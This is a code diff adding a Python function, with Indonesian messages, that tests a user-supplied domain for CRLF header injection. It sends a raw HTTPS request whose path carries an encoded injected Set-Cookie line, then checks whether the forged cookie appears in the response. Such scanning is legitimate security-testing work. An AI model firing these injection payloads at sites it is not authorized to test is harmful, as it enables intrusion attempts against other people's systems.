@@ -2069,3 +2069,26 @@ def pemburu_host_header_banyak():
         except Exception as e:
             print(domain, "=> GAGAL:", e)
     print("Total dicek:", len(domains), "| WASPADA:", waspada)
+
+def cek_crlf():
+    import socket, ssl
+    print("=== 165 CEK CRLF INJECTION ===")
+    domain = input("Domain (contoh google.com): ").strip().replace("https://","").replace("http://","").split("/")[0]
+    try:
+        ctx = ssl.create_default_context()
+        s = ctx.wrap_socket(socket.create_connection((domain,443),timeout=10), server_hostname=domain)
+        path = "/%0d%0aSet-Cookie:%20indra=123"
+        req = f"GET {path} HTTP/1.1\r\nHost: {domain}\r\nUser-Agent: Mozilla/5.0\r\nConnection: close\r\n\r\n"
+        s.sendall(req.encode())
+        data = s.recv(8192).decode(errors="ignore")
+        s.close()
+        status = data.splitlines()[0] if data else "-"
+        print("Domain :", domain)
+        print("Status :", status)
+        kepala = data.split("\r\n\r\n")[0].lower()
+        if "set-cookie: indra=123" in kepala:
+            print("Hasil : BAHAYA, cookie palsu indra=123 muncul di header")
+        else:
+            print("Hasil : AMAN, website tidak ketipu baris palsu")
+    except Exception as e:
+        print("Gagal:", e)
